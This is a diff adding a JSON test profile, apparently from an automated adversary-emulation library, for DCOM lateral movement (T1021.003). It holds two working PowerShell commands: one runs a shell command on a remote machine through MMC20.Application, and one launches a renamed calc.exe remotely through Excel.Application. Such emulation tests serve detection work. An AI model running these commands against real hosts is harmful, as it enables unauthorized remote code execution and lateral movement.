@@ -1,0 +1,32 @@
+{
+  "profile_id": "profile_t1021_003",
+  "name": "T1021.003: Remote Services: Distributed Component Object Model",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1021.003.",
+  "technique_ids": [
+    "T1021.003"
+  ],
+  "chain_sequence": [
+    1,
+    2
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1021.003",
+      "technique_name": "Remote Services: Distributed Component Object Model",
+      "name": "PowerShell Lateral Movement using MMC20",
+      "auto_generated_guid": "6dc74eb1-c9d6-4c53-b3b5-6f50ae339673",
+      "executor": "powershell",
+      "command": "[activator]::CreateInstance([type]::GetTypeFromProgID(\"MMC20.application\",\"#{computer_name}\")).Document.ActiveView.ExecuteShellCommand(\"c:\\windows\\system32\\calc.exe\", $null, $null, \"7\")\n"
+    },
+    {
+      "technique_id": "T1021.003",
+      "technique_name": "Remote Services: Distributed Component Object Model",
+      "name": "PowerShell Lateral Movement Using Excel Application Object",
+      "auto_generated_guid": "505f24be-1c11-4694-b614-e01ae1cd2570",
+      "executor": "powershell",
+      "command": "copy c:\\windows\\system32\\calc.exe 'C:\\users\\#{user}\\AppData\\local\\Microsoft\\WindowsApps\\foxprow.exe'\n$com = [System.Activator]::CreateInstance([type]::GetTypeFromProgID(\"Excel.Application\",\"#{computer_name}\"))\n$com.ActivateMicrosoftApp(\"5\")\n"
+    }
+  ]
+}
